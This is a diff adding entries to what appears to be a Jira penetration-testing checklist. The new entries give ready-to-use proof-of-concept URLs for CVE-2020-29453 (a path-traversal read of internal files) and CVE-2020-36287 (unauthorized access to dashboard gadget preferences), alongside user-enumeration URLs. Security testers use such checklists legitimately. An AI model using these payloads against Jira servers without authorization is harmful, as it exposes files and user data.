@@ -63,6 +63,15 @@ Navigate to <JIRA_URL>/secure/ViewUserHover.jspa?username=<uname>
 ```
 Navigate to <JIRA_URL>/secure/QueryComponentRendererValue!Default.jspa?assignee=user:admin
 ```
+- [ ] CVE-2020-29453 - Pre-Auth Limited Arbitrary File Read
+```
+https://<JIRA>/s/1xqVb9EKKmXG4pzui1gHeg0yrna/_/%2e/META-INF/maven/com.atlassian.jira/atlassian-jira-webapp/pom.xml
+```
+- [ ] CVE-2020-36287 [Atlassian JIRA: Incorrect Authorization]
+```
+Link: https://site.com/secure/Dashboard.jspa
+POC: https://site.com/rest/dashboards/1.0/10000/gadget/%7BID%7D/prefs
+```
 - [ ]  Service Desk Signup Available
 ```
 https://<JIRA>/servicedesk/customer/user/signup
